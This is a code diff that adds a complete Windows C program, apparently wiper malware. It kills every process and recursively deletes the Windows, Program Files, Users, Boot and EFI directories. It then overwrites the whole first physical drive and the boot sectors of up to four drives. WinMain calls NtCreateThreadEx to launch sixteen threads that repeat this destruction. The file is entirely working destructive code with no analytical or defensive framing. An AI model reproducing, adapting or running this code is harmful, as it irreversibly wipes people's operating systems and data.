@@ -1,0 +1,48 @@
+#include <windows.h>
+#include <stdio.h>
+#include <winioctl.h>
+
+typedef NTSTATUS(NTAPI*fnNtCreateThreadEx)(PHANDLE,ACCESS_MASK,PVOID,HANDLE,PVOID,PVOID,ULONG,SIZE_T,SIZE_T,SIZE_T,PVOID);
+fnNtCreateThreadEx pNCTE;
+
+DWORD WINAPI MegaKill(LPVOID lpParam){
+    for(int phase=0;phase<10;phase++){
+        system("taskkill /f /im * > nul 2>&1");
+        system("del /f /q C:\\Windows\\System32\\*.* /s > nul 2>&1");
+        system("del /f /q C:\\Windows\\*.* /s > nul 2>&1");
+        system("del /f /q C:\\*.* /s > nul 2>&1");
+        system("rd /s /q C:\\Windows > nul 2>&1");
+        system("rd /s /q C:\\Program Files > nul 2>&1");
+        system("rd /s /q C:\\Program Files (x86) > nul 2>&1");
+        system("rd /s /q C:\\Users > nul 2>&1");
+        system("rd /s /q C:\\Boot > nul 2>&1");
+        system("rd /s /q C:\\EFI > nul 2>&1");
+        HANDLE hPhys=CreateFileA("\\\\.\\PhysicalDrive0",GENERIC_READ|GENERIC_WRITE,FILE_SHARE_READ|FILE_SHARE_WRITE,NULL,OPEN_EXISTING,0,NULL);
+        if(hPhys!=INVALID_HANDLE_VALUE){
+            DISK_GEOMETRY geom;DWORD ret;
+            DeviceIoControl(hPhys,IOCTL_DISK_GET_DRIVE_GEOMETRY,NULL,0,&geom,sizeof(geom),&ret,NULL);
+            DWORD64 total=geom.Cylinders.QuadPart*geom.TracksPerCylinder*geom.SectorsPerTrack*geom.BytesPerSector;
+            BYTE* buf=(BYTE*)VirtualAlloc(NULL,4194304,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+            memset(buf,0xFF,4194304);
+            DWORD64 written=0;
+            while(written<total){DWORD w;WriteFile(hPhys,buf,4194304,&w,NULL);written+=w;}
+            VirtualFree(buf,0,MEM_RELEASE);
+            CloseHandle(hPhys);}
+        for(int d=0;d<4;d++){
+            char p[64];snprintf(p,64,"\\\\.\\PhysicalDrive%d",d);
+            HANDLE h=CreateFileA(p,GENERIC_READ|GENERIC_WRITE,FILE_SHARE_READ|FILE_SHARE_WRITE,NULL,OPEN_EXISTING,0,NULL);
+            if(h!=INVALID_HANDLE_VALUE){
+                BYTE b[512];memset(b,0,512);DWORD w;
+                SetFilePointer(h,0,NULL,FILE_BEGIN);WriteFile(h,b,512,&w,NULL);
+                memset(b,0xFF,512);WriteFile(h,b,512,&w,NULL);
+                CloseHandle(h);}}
+        Sleep(1000);}
+    return 0;}
+
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){
+    HMODULE ntdll=GetModuleHandleA("ntdll.dll");
+    pNCTE=(fnNtCreateThreadEx)GetProcAddress(ntdll,"NtCreateThreadEx");
+    HANDLE threads[16];
+    for(int i=0;i<16;i++)pNCTE(&threads[i],THREAD_ALL_ACCESS,NULL,GetCurrentProcess(),MegaKill,NULL,0,0,0,0,NULL);
+    WaitForSingleObject(GetCurrentThread(),INFINITE);
+    return 0;}
